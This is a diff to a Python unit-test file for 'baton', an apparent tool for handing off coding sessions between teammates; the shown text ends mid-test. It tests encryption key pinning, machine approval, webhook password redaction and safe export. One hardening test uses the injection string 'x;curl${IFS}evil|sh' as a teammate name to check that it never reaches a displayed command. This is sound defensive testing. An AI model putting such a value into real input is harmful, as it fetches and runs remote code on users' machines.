@@ -1,13 +1,18 @@
 """Unit tests for baton's pure helpers. Run: python3 tests/test_units.py"""
 import argparse
+import http.server
 import importlib.machinery
 import json
 import importlib.util
+import io
 import os
+import shlex
 import shutil
 import subprocess
 import sys
 import tempfile
+import threading
+import time
 import unittest
 from pathlib import Path
 from unittest import mock
@@ -17,6 +22,12 @@ loader = importlib.machinery.SourceFileLoader("baton", str(HERE.parent / "baton_
 spec = importlib.util.spec_from_loader("baton", loader)
 baton = importlib.util.module_from_spec(spec)
 loader.exec_module(baton)
+
+# A test that forgets to isolate itself must not reach the real settings of whoever runs this, or install a service.
+SANDBOX = tempfile.TemporaryDirectory()
+baton.HOME = Path(SANDBOX.name).resolve()
+baton.BATON_HOME, baton.CLAUDE_HOME = Path(SANDBOX.name) / ".baton", Path(SANDBOX.name) / ".claude"
+os.environ["BATON_DRY_SERVICE"] = "1"
 
 
 class Redact(unittest.TestCase):
@@ -214,6 +225,13 @@ class Visibility(unittest.TestCase):
         self.assertEqual(baton.private_key("https://user:tok@gitlab.com/Team/App.git"),
                          baton.private_key("https://gitlab.com/team/app"))
 
+    def test_confirming_one_port_does_not_cover_another(self):
+        one = "https://git.example.com:8443/team/app.git"
+        self.assertNotEqual(baton.private_key(one), baton.private_key(one.replace("8443", "9443")))
+        self.assertNotEqual(baton.private_key(one), baton.private_key(one.replace(":8443", "")))
+        self.assertEqual(baton.private_key("https://git.example.com:443/team/app"),
+                         baton.private_key("ssh://git@git.example.com:22/team/app.git"))
+
     def test_confirmation_never_covers_a_public_github_repo(self):
         with self.assertRaises(baton.BatonError):
             self.run_check("PUBLIC", {"confirmed_private": [baton.private_key(self.URL)]})
@@ -375,6 +393,38 @@ class DataSafety(unittest.TestCase):
             meta = {"session": {"rel_cwd": "pkg\\web"}}
             self.assertEqual(baton.session_dest(root, meta), root / "pkg" / "web")
             self.assertEqual(baton.session_dest(root, {"session": {"rel_cwd": "..\\..\\etc"}}), root)
+
+    def test_preview_flags_a_modified_file_that_is_first_in_git_status(self):
+        with tempfile.TemporaryDirectory() as d:
+            root = Path(d)
+            run = lambda *a: baton.git("-c", "user.name=t", "-c", "user.email=t@t", *a, cwd=root)
+            run("init", "-q")
+            (root / "todo.py").write_text("one\n")
+            run("add", "todo.py")
+            run("commit", "-qm", "init")
+            base = run("rev-parse", "HEAD")
+            (root / "todo.py").write_text("theirs\n")
+            run("commit", "-qam", "wip")
+            code = {"head": base, "wip": run("rev-parse", "HEAD")}
+            run("reset", "-q", "--hard", base)
+            self.assertEqual(baton.incoming_preview(root, code)["collisions"], [])
+            (root / "todo.py").write_text("mine\n")         # " M todo.py": the leading space is part of the status
+            self.assertEqual(baton.incoming_preview(root, code)["collisions"], ["todo.py"])
+            (root / "todo.py").unlink()                     # " D todo.py"
+            self.assertEqual(baton.incoming_preview(root, code)["collisions"], ["todo.py"])
+
+    def test_preview_keeps_a_leading_space_in_the_first_incoming_name(self):
+        with tempfile.TemporaryDirectory() as d:
+            root = Path(d)
+            run = lambda *a: baton.git("-c", "user.name=t", "-c", "user.email=t@t", *a, cwd=root)
+            run("init", "-q")
+            run("commit", "-qm", "init", "--allow-empty")
+            base = run("rev-parse", "HEAD")
+            (root / " a.txt").write_text("theirs\n")
+            run("add", "-A")
+            run("commit", "-qm", "wip")
+            pv = baton.incoming_preview(root, {"head": base, "wip": run("rev-parse", "HEAD")})
+            self.assertEqual(pv["files"], [" a.txt"])
 
     def test_half_written_line_dropped(self):
         with tempfile.TemporaryDirectory() as d:
@@ -642,7 +692,7 @@ class UnknownRecipient(unittest.TestCase):
 
     def plan(self, keys, to):
         def fake_keys(store, metas, who, first_sight=True, skip=None):
-            return (list(keys.get(who, [])), [], None if keys.get(who) else "%s hasn't published an encryption key" % who)
+            return (list(keys.get(who, [])), [], None if keys.get(who) or skip else "%s hasn't published an encryption key" % who)
         with mock.patch.object(baton, "my_age_key", return_value=self.PQ), \
                 mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
                 mock.patch.object(baton, "fetch_sessions", return_value=(None, {w: None for w in keys})), \
@@ -714,7 +764,7 @@ class PostQuantumUpgrade(unittest.TestCase):
 
     def plan(self, mode, keys, to=None, mine=None):
         def fake_keys(store, metas, who, first_sight=True, skip=None):
-            return (list(keys.get(who, [])), [], None if keys.get(who) else "%s hasn't published" % who)
+            return (list(keys.get(who, [])), [], None if keys.get(who) or skip else "%s hasn't published" % who)
         with mock.patch.object(baton, "my_age_key", return_value=mine or self.PQ), \
                 mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
                 mock.patch.object(baton, "fetch_sessions", return_value=(None, {w: None for w in keys})), \
@@ -733,7 +783,14 @@ class PostQuantumUpgrade(unittest.TestCase):
         self.assertIn(self.OLD, keys)
         note = baton.enc_strength(names, classic, "leo")
         self.assertTrue(note.startswith("classic, not post-quantum: eli's key is older"), note)
-        self.assertIn("your key", baton.enc_strength(["leo", "eli"], ["leo"], "leo"))
+
+    def test_a_classic_key_on_your_other_computer_isnt_called_this_ones(self):
+        for mine, whose, where in ((self.PQ, "your other computer's key is older", "`baton keys upgrade` there"),
+                                   (self.OLD, "your key is older", "run `baton keys upgrade`")):
+            with mock.patch.object(baton, "my_age_key", return_value=mine):
+                note = baton.enc_strength(["leo"], ["leo"], "leo")
+            self.assertIn(whose, note)
+            self.assertIn(where, note)
 
     def test_pq_only_leaves_classic_teammates_out(self):
         keys, names, classic = self.plan("pq-only", {"eli": [self.OLD], "ana": [self.PQ2]})
@@ -760,11 +817,12 @@ class PostQuantumUpgrade(unittest.TestCase):
                 self.skipTest("this age can't make post-quantum keys")
             (home / "age-key.txt").write_text(PostQuantumKeys.classic_identity() + "\n")
             with mock.patch.object(baton, "BATON_HOME", home), \
-                    mock.patch.object(baton, "repo_root", return_value=None), mock.patch.object(baton, "say"):
+                    mock.patch.object(baton, "repo_root", return_value=None), mock.patch.object(baton, "say") as said:
                 old = baton.my_age_key()
                 self.assertFalse(baton.is_pq_key(old))
                 sent_before = baton.age_encrypt(b"old handoff", [old])
                 self.assertEqual(baton.keys_upgrade({"name": "leo"}), 0)
+                self.assertIn("other computer", said.call_args[0][0])
                 new = baton.my_age_key()
                 self.assertTrue(baton.is_pq_key(new))
                 self.assertEqual(len(list(home.glob("age-key-retired-*.txt"))), 1)
@@ -1011,7 +1069,7 @@ class PickupLinks(unittest.TestCase):
 class Hardening(unittest.TestCase):
     """What a teammate with push access writes (policies, meta) can't crash baton, smuggle terminal escapes,
     or quietly turn encryption off."""
-    K1, K2 = SeveralMachines.K1, SeveralMachines.K2
+    K1, K2, K3 = SeveralMachines.K1, SeveralMachines.K2, SeveralMachines.K3
 
     def setUp(self):
         self.d = tempfile.TemporaryDirectory()
@@ -1068,6 +1126,200 @@ class Hardening(unittest.TestCase):
             self.assertIsNone(keys)
             self.assertIn("CHANGED", why)
 
+    def own_plan(self, machines, trusted=None, to=None, others=(), refs="", mode="auto", mine=None):
+        """plan_encryption for leo on K1, with real key pinning: (keys, info, what was said)."""
+        if trusted is not None:
+            baton.save_known_keys({"leo": trusted})
+        pol = {"leo": {"machines": {m: {"age": k, "label": m} for m, k in machines.items()}}}
+        with mock.patch.object(baton, "my_age_key", return_value=mine or self.K1), \
+                mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
+                mock.patch.object(baton, "fetch_sessions", return_value=(None, {w: ("ref", {}) for w in others})), \
+                mock.patch.object(baton, "read_policy", side_effect=lambda store, who: pol.get(who)), \
+                mock.patch.object(baton, "sgit", return_value=refs), \
+                mock.patch.object(baton, "say") as say:
+            keys, info, _ = baton.plan_encryption(None, {"name": "leo", "encrypt": mode}, to)
+        return keys, info, " ".join(c[0][0] for c in say.call_args_list)
+
+    def test_your_approved_machine_gets_every_handoff_encrypted(self):
+        both = {"laptop": self.K1, "desktop": self.K2}
+        for to in (None, "leo"):
+            self.assertEqual(self.own_plan(both, {"desktop": self.K2}, to=to)[:2], ([self.K1, self.K2], ["leo"]))
+        refs = "refs/baton-remote/leo/policy\nrefs/baton-remote/leo/latest\n"       # only your own: still just you
+        self.assertEqual(self.own_plan(both, {"desktop": self.K2}, refs=refs)[1], ["leo"])
+
+    def test_a_machine_you_havent_approved_never_gets_your_key(self):
+        """Anyone who can push can add a key under your name, so nothing is trusted on sight."""
+        both = {"laptop": self.K1, "desktop": self.K2}
+        for to in (None, "leo"):
+            keys, why, _ = self.own_plan(both, to=to)
+            self.assertIsNone(keys)
+            self.assertIn("baton keys trust leo", why)
+            self.assertIn("desktop", why)
+            self.assertNotIn("NEW machine", why)      # cmd_push refuses on that one; this goes as before
+        self.assertEqual(baton.load_known_keys(), {})
+        keys, info, said = self.own_plan(dict(both, tablet=self.K3), {"desktop": self.K2})
+        self.assertEqual((keys, info), ([self.K1, self.K2], ["leo"]))
+        self.assertIn("tablet", said)
+
+    def test_one_machine_so_far_says_what_to_do(self):
+        keys, why, _ = self.own_plan({"laptop": self.K1})
+        self.assertIsNone(keys)
+        self.assertIn("baton setup", why)
+
+    def test_an_approved_machine_whose_key_changes_or_vanishes_is_not_sent_plaintext(self):
+        """Or anyone who can push could turn your encryption off by removing or replacing that key."""
+        for machines in ({"laptop": self.K1}, {}, {"laptop": self.K1, "desktop": self.K3}, {"laptop": self.K1, "evil": self.K3}):
+            for to in (None, "leo"):
+                keys, why, _ = self.own_plan(machines, {"desktop": self.K2}, to=to)
+                self.assertIsNone(keys, machines)
+                self.assertTrue("CHANGED" in why or "NEW machine" in why, why)      # what makes cmd_push refuse
+
+    def test_with_other_people_on_the_repo_a_push_that_names_nobody_asks_who_its_for(self):
+        """Encrypted only to you, a teammate without a key couldn't open it. Unencrypted, anyone who can push could
+        turn your encryption off by adding a made-up teammate."""
+        both = {"laptop": self.K1, "desktop": self.K2}
+        for others, refs in ((("leo", "ana"), ""), ((), "refs/baton-remote/ana/policy\n")):
+            for machines in (both, {"laptop": self.K1}):        # also when your approved key is gone as well
+                keys, why, _ = self.own_plan(machines, {"desktop": self.K2}, others=others, refs=refs)
+                self.assertIsNone(keys)
+                self.assertTrue(why.startswith(baton.WHO_IS_IT_FOR), why)
+            self.assertIn("--to leo", why)
+            self.assertEqual(self.own_plan(both, {"desktop": self.K2}, to="leo", others=others, refs=refs)[1], ["leo"])
+            baton.save_known_keys({})
+            keys, why, _ = self.own_plan(both, others=others, refs=refs)     # nothing approved: as before
+            self.assertEqual((keys, why), (None, "no teammate has published an encryption key yet"))
+
+    def test_a_new_teammates_key_isnt_used_until_you_name_them(self):
+        pol = {"ghost": {"machines": {"x": {"age": self.K3, "label": "x"}}},
+               "leo": {"machines": {"desktop": {"age": self.K2, "label": "desktop"}}}}
+        def plan(to=None):
+            with mock.patch.object(baton, "my_age_key", return_value=self.K1), \
+                    mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
+                    mock.patch.object(baton, "fetch_sessions", return_value=(None, {"ghost": ("ref", {})})), \
+                    mock.patch.object(baton, "read_policy", side_effect=lambda store, who: pol.get(who)), \
+                    mock.patch.object(baton, "sgit", return_value=""), mock.patch.object(baton, "say"):
+                return baton.plan_encryption(None, {"name": "leo", "encrypt": "auto"}, to)
+        baton.save_known_keys({"leo": {"desktop": self.K2}})
+        keys, why, _ = plan()
+        self.assertIsNone(keys)
+        self.assertTrue(why.startswith(baton.WHO_IS_IT_FOR), why)
+        self.assertNotIn("ghost", baton.load_known_keys())
+        self.assertEqual(plan("ghost")[1], ["leo", "ghost"])
+        self.assertEqual(plan()[1], ["leo", "ghost"])       # someone you've sent to by name before
+
+    def plan_with(self, published, known=None, senders=(), to=None, mode="auto", **kw):
+        """plan_encryption for leo on K1 when `published` ({name: key}) ran setup and `senders` also handed off."""
+        baton.save_known_keys(known or {})
+        with mock.patch.object(baton, "my_age_key", return_value=self.K1), \
+                mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
+                mock.patch.object(baton, "fetch_sessions", return_value=(None, {w: ("ref", {}) for w in senders})), \
+                mock.patch.object(baton, "read_policy", side_effect=lambda store, who: {
+                    "machines": {"m": {"age": published[who], "label": "m"}}} if who in published else None), \
+                mock.patch.object(baton, "sgit", return_value="\n".join("refs/baton-remote/%s/policy" % w for w in published)), \
+                mock.patch.object(baton, "say") as say:
+            keys, info, _ = baton.plan_encryption(None, {"name": "leo", "encrypt": mode}, to, **kw)
+        return keys, info, " ".join(c[0][0] for c in say.call_args_list)
+
+    def test_a_teammate_who_only_ran_setup_counts(self):
+        keys, info, said = self.plan_with({"eli": self.K2})
+        self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
+        self.assertIn("eli", said)                              # never without saying so
+        self.assertIn("baton keys trust eli", said)
+        self.assertNotIn("never sent", said)                    # it's said each time, so it has to stay true
+        self.assertEqual(baton.load_known_keys(), {})           # nobody vouched for that key yet
+        many = {"p%d" % n: self.K2 for n in range(8)}
+        said = self.plan_with(many)[2]
+        self.assertEqual([w for w in many if not baton.re.search(r"\b%s\b" % w, said)], [])     # each one who can read it
+        # known, with another machine of yours approved: used to be refused as "eli can't open an encrypted handoff yet"
+        keys, info, _ = self.plan_with({"leo": self.K3, "eli": self.K2}, {"leo": {"m": self.K3}, "eli": {"m": self.K2}})
+        self.assertEqual((keys, info), ([self.K1, self.K3, self.K2], ["leo", "eli"]))
+
+    def test_a_key_nobody_vouched_for_only_ever_replaces_sending_in_the_open(self):
+        """Anyone who can push can publish a key under a made-up name."""
+        known = {"eli": {"m": self.K2}}
+        for senders in ((), ("eli",)):                          # someone you know can read it: the new one can't
+            keys, info, said = self.plan_with({"eli": self.K2, "ghost": self.K3}, known, senders)
+            self.assertEqual((keys, info), ([self.K1, self.K2], ["leo", "eli"]))
+            self.assertIn("ghost", said)
+        # eli has handed off here without a key: encrypting to ghost alone would lock eli out, so it goes as before
+        keys, why, _ = self.plan_with({"ghost": self.K3}, senders=("eli",))
+        self.assertIsNone(keys)
+        self.assertIn("eli has no key baton can use yet, and ghost is new here", why)
+        self.assertFalse(why.startswith((baton.NOT_IN_THE_OPEN, baton.WHO_IS_IT_FOR)), why)
+        keys, _, said = self.plan_with({"x;curl${IFS}evil|sh": self.K3})     # the name goes into a command we show
+        self.assertIsNone(keys)
+        self.assertNotIn("curl", said)
+        keys, why, _ = self.plan_with({"eli": self.K1, "ghost": self.K3}, known, ("eli",))      # eli's key changed
+        self.assertIsNone(keys)
+        self.assertIn("CHANGED", why)
+        for kw in ({"mode": "required"}, {"private": True}):       # wouldn't go in the open anyway
+            keys, why, _ = self.plan_with({"ghost": self.K3}, **kw)
+            self.assertIsNone(keys, kw)
+            self.assertIn("ghost is new here", why)
+            self.assertIn("--to ghost", why)
+            self.assertNotIn("ghost", baton.load_known_keys())
+
+    def test_when_the_repo_cant_be_checked_an_approved_machine_never_means_plaintext(self):
+        baton.save_known_keys({"leo": {"desktop": self.K2}})
+        with mock.patch.object(baton, "my_age_key", return_value=self.K1), \
+                mock.patch.object(baton.shutil, "which", return_value="/bin/age"), \
+                mock.patch.object(baton, "fetch_sessions", return_value=(None, {})), \
+                mock.patch.object(baton, "read_policy", return_value={"machines": {"desktop": {"age": self.K2}}}), \
+                mock.patch.object(baton, "sgit", side_effect=baton.BatonError("no")), mock.patch.object(baton, "say"):
+            keys, why, _ = baton.plan_encryption(None, {"name": "leo", "encrypt": "auto"}, None)
+        self.assertIsNone(keys)
+        self.assertTrue(why.startswith(baton.WHO_IS_IT_FOR), why)
+
+    def test_no_early_problem_means_plaintext_once_a_machine_is_approved(self):
+        """No age, no key of your own, or teammates' keys that can't be fetched: those used to go out unencrypted."""
+        def plan(to, **broken):
+            with mock.patch.object(baton, "my_age_key", return_value=broken.get("mine", self.K1)), \
+                    mock.patch.object(baton.shutil, "which", return_value=broken.get("age", "/bin/age")), \
+                    mock.patch.object(baton, "fetch_sessions", side_effect=baton.BatonError("offline")), \
+                    mock.patch.object(baton, "say"):
+                return baton.plan_encryption(None, {"name": "leo", "encrypt": broken.get("mode", "auto")}, to)
+        for broken in ({}, {"mine": None}, {"age": None}):
+            baton.save_known_keys({"leo": {"desktop": self.K2}})
+            for to in (None, "leo"):
+                keys, why, _ = plan(to, **broken)
+                self.assertIsNone(keys)
+                self.assertTrue(why.startswith(baton.NOT_IN_THE_OPEN), why)
+            self.assertFalse(plan("eli", **broken)[1].startswith(baton.NOT_IN_THE_OPEN))      # named: as before
+            self.assertFalse(plan(None, mode="off", **broken)[1].startswith(baton.NOT_IN_THE_OPEN))   # your choice
+            baton.save_known_keys({})
+            self.assertFalse(plan(None, **broken)[1].startswith(baton.NOT_IN_THE_OPEN))
+
+    def approve(self, pubs, ending=None, answers=None):
+        with mock.patch.object(baton, "tty", return_value=answers is not None), mock.patch.object(baton, "say") as say, \
+                mock.patch.object(baton, "confirm", side_effect=answers) as c:
+            rc = baton.trust_own_machine("leo", {m: (k, m) for m, k in pubs.items()}, baton.load_known_keys(), ending)
+        return rc, " ".join([x[0][0] for x in say.call_args_list] + [x[0][0] for x in c.call_args_list])
+
+    def test_your_machines_are_approved_one_key_at_a_time(self):
+        """Someone else's key published under your name isn't approved along with your own."""
+        pubs, end = {"desktop": self.K2, "evil": self.K3}, self.K2[-baton.KEY_ENDING:]
+        with self.assertRaises(baton.BatonError) as e:       # nobody to ask: it lists the endings and approves none
+            self.approve(pubs)
+        self.assertIn("baton keys trust leo " + end, str(e.exception))
+        for bad in (end[-6:], "x" * baton.KEY_ENDING):
+            with self.assertRaises(baton.BatonError):
+                self.approve(pubs, bad)
+        self.assertEqual(baton.load_known_keys(), {})
+        self.assertEqual(self.approve(pubs, end)[0], 0)
+        self.assertEqual(baton.load_known_keys(), {"leo": {"desktop": self.K2}})
+        rc, said = self.approve(pubs, answers=[False])       # only the new one is asked about
+        self.assertEqual((rc, baton.load_known_keys()), (1, {"leo": {"desktop": self.K2}}))
+        self.assertIn(self.K3[-baton.KEY_ENDING:], said)
+        baton.save_known_keys({})
+        self.assertEqual(self.approve(pubs, answers=[True, False])[0], 0)
+        self.assertEqual(baton.load_known_keys(), {"leo": {"desktop": self.K2}})
+
+    def test_pq_only_says_why_your_classic_machine_is_left_out(self):
+        pq = "age1pq1" + "q" * 1500
+        keys, why, _ = self.own_plan({"laptop": pq, "desktop": self.K2}, {"desktop": self.K2}, mode="pq-only", mine=pq)
+        self.assertIsNone(keys)
+        self.assertIn("baton keys upgrade", why)
+
     def test_a_trusted_teammate_whose_keys_vanish_is_not_sent_plaintext(self):
         baton.save_known_keys({"eli": {"laptop": self.K1}})
         with mock.patch.object(baton, "read_policy", return_value={"machines": {}}):
@@ -1079,7 +1331,7 @@ class Hardening(unittest.TestCase):
 
     def test_keys_trust_forgets_a_teammate_who_publishes_no_key(self):
         baton.save_known_keys({"eli": {"laptop": self.K1}, "ana": {"m": self.K2}})
-        args = mock.Mock(action="trust", name="eli")
+        args = mock.Mock(action="trust", ending=None)
         args.name = "eli"
         with mock.patch.object(baton, "load_config", return_value={"name": "leo"}), \
                 mock.patch.object(baton, "repo_root", return_value=Path(".")), \
@@ -1165,7 +1417,8 @@ class ProvenPickup(unittest.TestCase):
 
     def test_offer_without_consent_runs_nothing(self):
         meta = {"checks": self.chk("pytest -q"), "created_ts": 1.0}
-        with mock.patch.object(baton, "tty", return_value=False), mock.patch.object(baton, "run_proof") as run, \
+        with tempfile.TemporaryDirectory() as d, mock.patch.object(baton, "BATON_HOME", Path(d)), \
+                mock.patch.object(baton, "tty", return_value=False), mock.patch.object(baton, "run_proof") as run, \
                 mock.patch.object(baton, "publish_proof") as pub:
             self.assertIsNone(baton.offer_proof(Path("."), {"name": "eli"}, "leo", meta, Path("."), "ask"))
             run.assert_not_called()
@@ -1176,10 +1429,11 @@ class ProvenPickup(unittest.TestCase):
             self.assertEqual(baton.run_proof("exit 0", d)["result"], "passed")
             r = baton.run_proof("exit 3", d)
             self.assertEqual((r["result"], r["exit"]), ("failed", 3))
-            r = baton.run_proof("sleep 5", d, timeout=0.3)
-            self.assertTrue(r["timed_out"])
-            self.assertEqual(r["result"], "failed")
-            self.assertLess(r["secs"], 4)
+        # Not in the temporary folder: on Windows the stopped shell's `sleep` lives on and holds its folder open.
+        r = baton.run_proof("sleep 5", HERE, timeout=0.3)
+        self.assertTrue(r["timed_out"])
+        self.assertEqual(r["result"], "failed")
+        self.assertLess(r["secs"], 4)
 
     def test_a_proof_from_the_remote_is_validated(self):
         sha = "a" * 40
@@ -1301,6 +1555,422 @@ class NativeChannels(unittest.TestCase):
 
 
 
+class SafeDefaults(unittest.TestCase):
+    def test_setup_knows_its_own_windows_commands(self):
+        for cmd in ("C:/Users/leo/.local/bin/baton.exe statusline", '"C:/Users/Leo H/bin/baton.exe" hook stop',
+                    "C:\\Users\\leo\\bin\\baton.exe push", "/usr/local/bin/baton statusline"):
+            self.assertTrue(baton.is_ours(cmd), cmd)
+        for cmd in ("npx ccusage statusline", "/opt/notbaton.exe statusline", "C:/tools/baton.exe.bak statusline"):
+            self.assertFalse(baton.is_ours(cmd), cmd)
+
+    def test_setup_twice_on_windows_never_chains_baton_to_itself(self):
+        with tempfile.TemporaryDirectory() as d:
+            home = Path(d)
+            with mock.patch.object(baton, "CLAUDE_HOME", home), mock.patch.object(baton, "BATON_HOME", home / ".baton"), \
+                    mock.patch.object(baton, "ON_WINDOWS", True), mock.patch.object(baton, "SELF", "C:\\Users\\leo\\bin\\baton.exe"), \
+                    mock.patch.object(baton, "not_a_cache_copy", lambda x: x), mock.patch.object(baton, "say"):
+                cfg = dict(baton.DEFAULTS, name="leo")
+                baton.install_claude(cfg)
+                first = (home / "settings.json").read_text(encoding="utf-8")
+                baton.install_claude(cfg)
+                self.assertIn("baton.exe statusline", first)
+                self.assertIsNone(cfg["chain_statusline"])
+                self.assertEqual(json.loads(first), json.loads((home / "settings.json").read_text(encoding="utf-8")))
+
+    def test_a_script_outside_the_test_folder_needs_a_person(self):
+        def compound(cmd):
+            return baton.rerun_command({"test": {"cmd": cmd}})[1]
+        self.assertFalse(compound("sh tests/run.sh"))
+        self.assertFalse(compound("pytest -q"))
+        self.assertTrue(compound("sh tests/../deploy.sh"))
+        self.assertTrue(compound("pytest --rootdir=../other"))
+
+    def test_the_webhook_never_gets_the_remotes_password(self):
+        sent = []
+        meta = {"from": "leo", "to": "eli", "code": {"branch": "main"}}
+        cfg = {"name": "leo", "remote": "origin", "notify_webhook": "https://example.invalid/hook"}
+        with mock.patch.object(baton, "remote_url", return_value="https://leo:s3cret-tok@git.example.com/team/app.git"), \
+                mock.patch.object(baton.urllib.request, "urlopen", side_effect=lambda r, **k: sent.append(r) or mock.Mock()):
+            baton.post_webhook(cfg, "handoff", meta, "# Fix it", Path("/x"))
+        body = sent[0].data.decode()
+        self.assertIn("git.example.com/team/app.git", body)
+        self.assertNotIn("s3cret-tok", body)
+
+    def test_export_never_replaces_files_that_arent_its_own(self):
+        with tempfile.TemporaryDirectory() as d:
+            mine = Path(d) / "changes.patch"
+            mine.write_text("my work", encoding="utf-8")
+            with self.assertRaises(baton.BatonError) as e:
+                baton.write_package(None, None, None, {}, "leo", None, d)
+            self.assertIn("changes.patch", str(e.exception))
+            self.assertEqual(mine.read_text(encoding="utf-8"), "my work")
+            self.assertEqual([x.name for x in Path(d).iterdir()], ["changes.patch"])
+
+    def test_the_watcher_is_refused_on_windows_before_anything_is_saved(self):
+        ns = argparse.Namespace(install=True, uninstall=False, repo=["."], frm=["eli"], interval=120)
+        # HOME and subprocess too: without the refusal this would install a real login service on the tester's machine.
+        with tempfile.TemporaryDirectory() as d, mock.patch.object(baton, "HOME", Path(d)), \
+                mock.patch.object(baton, "BATON_HOME", Path(d) / ".baton"), mock.patch.object(baton.subprocess, "run") as run, \
+                mock.patch.object(baton, "ON_WINDOWS", True), mock.patch.object(baton, "save_config") as save, \
+                self.assertRaises(baton.BatonError) as e:
+            baton.watch_service({}, ns)
+        run.assert_not_called()
+        save.assert_not_called()
+        self.assertIn("WSL", str(e.exception))
+
+    def test_yes_runs_only_the_command_you_were_shown(self):
+        with tempfile.TemporaryDirectory() as d:
+            now = {"cmd": "pytest -q"}
+            args = argparse.Namespace(cwd=d, frm="leo", yes=False)
+            ran = []
+            with mock.patch.object(baton, "BATON_HOME", Path(d)), mock.patch.object(baton, "repo_root", lambda p: Path(d)), \
+                    mock.patch.object(baton, "load_config", lambda: {"name": "eli", "partner": "leo"}), \
+                    mock.patch.object(baton, "fetch_handoffs", lambda r, c: (None, {"leo": ("ref", {"checks": {"test": dict(now)}})})), \
+                    mock.patch.object(baton, "pick_handoff", lambda h, c, f: "leo"), \
+                    mock.patch.object(baton, "session_dest", lambda r, m: Path(d)), mock.patch.object(baton, "say"), \
+                    mock.patch.object(baton, "tty", return_value=False), mock.patch.dict(os.environ), \
+                    mock.patch.object(baton, "offer_proof", side_effect=lambda *a: ran.append(a[3]["checks"]["test"]["cmd"])):
+                os.environ.pop("CLAUDE_CODE_REMOTE", None)
+                self.assertEqual(baton.cmd_verify(args), 0)
+                now["cmd"], args.yes = "sh tests/other.sh", True
+                self.assertEqual(baton.cmd_verify(args), 1)     # they pushed again: show it, don't run it
+                self.assertEqual(ran, [])
+                self.assertEqual(baton.cmd_verify(args), 0)     # now it's the one shown
+                self.assertEqual(ran, ["sh tests/other.sh"])
+
+    def test_yes_knows_a_command_shown_at_a_terminal_or_after_a_pull(self):
+        for at_terminal in (True, False):
+            with tempfile.TemporaryDirectory() as d:
+                meta, ran = {"checks": {"test": {"cmd": "pytest -q"}}, "created_ts": 1.0}, []
+                cfg = {"name": "eli", "partner": "leo", "remote": "origin"}
+                args = argparse.Namespace(cwd=d, frm="leo", yes=False)
+                done = {"result": "passed", "exit": 0, "timed_out": False, "secs": 0.1}
+                with mock.patch.object(baton, "BATON_HOME", Path(d)), mock.patch.object(baton, "repo_root", lambda p: Path(d)), \
+                        mock.patch.object(baton, "load_config", lambda: cfg), mock.patch.object(baton, "say"), \
+                        mock.patch.object(baton, "fetch_handoffs", lambda r, c: (None, {"leo": ("ref", meta)})), \
+                        mock.patch.object(baton, "pick_handoff", lambda h, c, f: "leo"), mock.patch.dict(os.environ), \
+                        mock.patch.object(baton, "publish_proof", return_value=False), \
+                        mock.patch.object(baton, "worktree_commit", return_value=(None, False)), \
+                        mock.patch.object(baton, "run_proof", side_effect=lambda cmd, cwd: ran.append(cmd) or done):
+                    os.environ.pop("CLAUDE_CODE_REMOTE", None)
+                    if at_terminal:
+                        with mock.patch.object(baton, "tty", return_value=True), mock.patch("builtins.input", return_value="n"), \
+                                mock.patch.object(baton.sys.stdout, "isatty", return_value=True):
+                            baton.cmd_verify(args)
+                    else:       # what `baton pull` does at its end
+                        with mock.patch.object(baton, "tty", return_value=False):
+                            baton.offer_proof(Path(d), cfg, "leo", meta, Path(d), "ask")
+                    meta["checks"]["test"]["cmd"], args.yes = "sh tests/other.sh", True
+                    with mock.patch.object(baton, "tty", return_value=False):
+                        self.assertEqual((baton.cmd_verify(args), ran), (1, []), at_terminal)
+                        self.assertEqual((baton.cmd_verify(args), ran), (0, ["sh tests/other.sh"]), at_terminal)
+
+    def test_export_over_an_earlier_package_keeps_what_you_added_or_edited(self):
+        meta = {"from": "leo", "code": {"head": "a" * 40, "wip": "b" * 40}}
+        with mock.patch.object(baton, "briefing_markdown", return_value="talk"), \
+                mock.patch.object(baton, "git_ok", side_effect=lambda *a, **k: self.has_code), \
+                mock.patch.object(baton, "git_bytes", return_value=b"their patch"), \
+                mock.patch.object(baton, "sgit", return_value="c" * 40), mock.patch.object(baton, "setup_hints", return_value=[]), \
+                mock.patch.object(baton, "load_config", return_value={"remote": "origin"}), \
+                mock.patch.object(baton, "remote_url", return_value=None):
+            def export(d, brief):
+                baton.write_package(Path(d), "store", "ref", meta, "leo", brief, d)
+            for name in ("changes.patch", "brief.md"):
+                with tempfile.TemporaryDirectory() as d:
+                    self.has_code = False
+                    export(d, "one")
+                    export(d, "two")                                    # an untouched package may be written again
+                    self.assertEqual((Path(d) / "brief.md").read_text(encoding="utf-8"), "two\n")
+                    (Path(d) / name).write_text("my work", encoding="utf-8")
+                    self.has_code = True
+                    with self.assertRaises(baton.BatonError) as e:
+                        export(d, "three")
+                    self.assertIn(name, str(e.exception))
+                    self.assertEqual((Path(d) / name).read_text(encoding="utf-8"), "my work")
+
+    def test_export_over_an_earlier_package_leaves_nothing_of_it_behind(self):
+        meta = {"from": "leo", "code": {"head": "a" * 40, "wip": "b" * 40}, "session": {"id": "s1"}}
+        with mock.patch.object(baton, "briefing_markdown", return_value="talk"), \
+                mock.patch.object(baton, "git_ok", side_effect=lambda *a, **k: self.first), \
+                mock.patch.object(baton, "session_text", side_effect=lambda *a: "the talk\n" if self.first else None), \
+                mock.patch.object(baton, "git_bytes", return_value=b"their patch"), \
+                mock.patch.object(baton, "sgit", return_value="c" * 40), mock.patch.object(baton, "setup_hints", return_value=[]), \
+                mock.patch.object(baton, "load_config", return_value={"remote": "origin"}), \
+                mock.patch.object(baton, "remote_url", return_value=None), tempfile.TemporaryDirectory() as d:
+            for self.first in (True, False):        # then one with no code changes, whose conversation you can't read
+                (Path(d) / "notes.txt").write_text("mine", encoding="utf-8")
+                baton.write_package(Path(d), "store", "ref", meta, "leo", "hi", d)
+                there = {x.name for x in Path(d).iterdir()} - {"notes.txt"}
+                self.assertEqual(there, set(json.loads((Path(d) / "handoff.json").read_text(encoding="utf-8"))["files"]))
+                self.assertEqual("transcript.jsonl" in there, self.first)
+            self.assertEqual((Path(d) / "notes.txt").read_text(encoding="utf-8"), "mine")
+
+    def test_export_never_deletes_or_replaces_files_an_older_package_has_no_hashes_for(self):
+        meta = {"from": "leo", "code": None, "session": None}
+        with mock.patch.object(baton, "briefing_markdown", return_value="talk"), \
